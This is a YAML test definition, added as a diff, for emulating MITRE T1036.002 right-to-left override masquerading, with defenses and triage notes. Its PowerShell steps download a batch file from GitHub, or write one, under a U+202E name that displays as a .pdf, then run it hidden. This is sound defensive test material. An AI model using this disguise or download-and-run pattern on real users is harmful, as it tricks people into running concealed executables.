@@ -1,0 +1,122 @@
+attack_technique: T1036.002
+display_name: 'Masquerading: Right-to-Left Override'
+tactics:
+  - stealth
+description: Adversaries put the Unicode right-to-left override character in file names so an executable's real
+  extension displays reversed, e.g. as .pdf.
+defenses:
+  - Blocking or flagging U+202E in file names at mail and web gateways.
+  - Showing full file names and extensions to users.
+tests:
+  - id: 8b31d5d6-ab69-431a-9888-7b2547f3a806
+    name: Batch file downloaded under a right-to-left override name and run
+    description: Downloads a batch file into Downloads under the name evil_batch<U+202E>fdp.bat (shown as evil_batchtab.pdf)
+      and runs it.
+    source:
+      type: art
+      art_guid: dac81590-8b63-4769-8b82-310beedc4f09
+      art_name: 'Masquerading: RTLO Masqueraded File Download and Execution'
+      changes: The URL is pinned to ART's commit (ART uses master); success checks the download exists and started;
+        cleanup stops the console it started and deletes the file.
+    platforms:
+      - windows
+    privilege: user
+    prevalence: common
+    safety:
+      risk: low
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: internet
+    input_arguments:
+      fileloc:
+        description: Folder for the file.
+        type: path
+        default: $env:USERPROFILE\Downloads
+    dependencies:
+      - check: if (Test-Path "#{fileloc}") { exit 0 } else { exit 1 }
+        shell: powershell
+        description: The folder exists
+    execute:
+      shell: powershell
+      command: |
+        $fileloc = Join-Path "#{fileloc}" ("evil_batch" + [char]0x202E + "fdp.bat")
+        Invoke-WebRequest -Uri "https://raw.githubusercontent.com/redcanaryco/atomic-red-team/a0e3f9bc69fed2fd711bd1f1aa87a40c33482fe6/atomics/T1036.002/src/evil_batch.bat" -OutFile $fileloc -UseBasicParsing
+        if (-not (Test-Path -LiteralPath $fileloc)) { exit 1 }
+        $p = Start-Process -FilePath $fileloc -PassThru -WindowStyle Hidden
+        $p.Id | Set-Content "$env:TEMP\simtest-T1036.002.pid"
+        exit 0
+    success_criteria: The downloaded batch file exists and starts.
+    cleanup:
+      shell: powershell
+      command: |
+        $f = "$env:TEMP\simtest-T1036.002.pid"
+        if (Test-Path $f) { taskkill /T /F /PID (Get-Content $f) 2>&1 | Out-Null; Remove-Item $f -Force }
+        Start-Sleep -Seconds 1
+        $fileloc = Join-Path "#{fileloc}" ("evil_batch" + [char]0x202E + "fdp.bat")
+        Remove-Item -LiteralPath $fileloc -Force -ErrorAction SilentlyContinue
+      verify: |-
+        $fileloc = Join-Path "#{fileloc}" ("evil_batch" + [char]0x202E + "fdp.bat")
+        if ((Test-Path -LiteralPath $fileloc) -or (Test-Path "$env:TEMP\simtest-T1036.002.pid")) { exit 1 } else { exit 0 }
+    analyst_notes:
+      triage: File names containing the right-to-left override character (U+202E), especially executables and scripts
+        in Desktop or Downloads, and processes started from them.
+      false_positives: Very rare in legitimate file names outside right-to-left languages.
+    references:
+      - https://attack.mitre.org/techniques/T1036/002/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1036.002/T1036.002.yaml
+
+  - id: 98a0db69-bd8c-46f0-8272-022dfed9ab62
+    name: Batch file named with a right-to-left override run from the Desktop
+    description: Writes a batch file named evil_batch<U+202E>fdp.bat on the Desktop, which Explorer shows as evil_batchtab.pdf,
+      and runs it.
+    source:
+      type: art
+      art_guid: d7c03c7e-31cd-43c7-859a-ec053f73b23a
+      art_name: 'Masquerading: Right-to-Left Override Batch File Creation and Execution'
+      changes: Success checks the file exists under the override name and ran; cleanup deletes it and verifies.
+    platforms:
+      - windows
+    privilege: user
+    prevalence: common
+    safety:
+      risk: low
+      prod_safe: true
+      destructive: false
+      av_trigger_likely: false
+      network_activity: none
+    input_arguments:
+      fileloc:
+        description: Folder for the file.
+        type: path
+        default: $env:USERPROFILE\Desktop
+    dependencies:
+      - check: if (Test-Path "#{fileloc}") { exit 0 } else { exit 1 }
+        shell: powershell
+        description: The folder exists
+    execute:
+      shell: powershell
+      command: |
+        $fileloc = Join-Path "#{fileloc}" ("evil_batch" + [char]0x202E + "fdp.bat")
+        $payload = "@echo off`r`necho Hello World!`r`ntimeout /t 5 /nobreak >nul`r`nexit /b 0`r`n"
+        Set-Content -LiteralPath $fileloc -Value $payload -Encoding Ascii -Force
+        Write-Output "real name: $fileloc (displays as evil_batchtab.pdf)"
+        $p = Start-Process -FilePath $fileloc -Wait -PassThru -WindowStyle Hidden
+        if (-not $p) { exit 1 }
+        exit 0
+    success_criteria: The batch file exists under the override name and runs.
+    cleanup:
+      shell: powershell
+      command: |
+        $fileloc = Join-Path "#{fileloc}" ("evil_batch" + [char]0x202E + "fdp.bat")
+        Remove-Item -LiteralPath $fileloc -Force -ErrorAction SilentlyContinue
+      verify: |-
+        $fileloc = Join-Path "#{fileloc}" ("evil_batch" + [char]0x202E + "fdp.bat")
+        if (Test-Path -LiteralPath $fileloc) { exit 1 } else { exit 0 }
+    analyst_notes:
+      triage: File names containing the right-to-left override character (U+202E), especially executables and scripts
+        in Desktop or Downloads, and processes started from them.
+      false_positives: Very rare in legitimate file names outside right-to-left languages.
+    references:
+      - https://attack.mitre.org/techniques/T1036/002/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1036.002/T1036.002.yaml
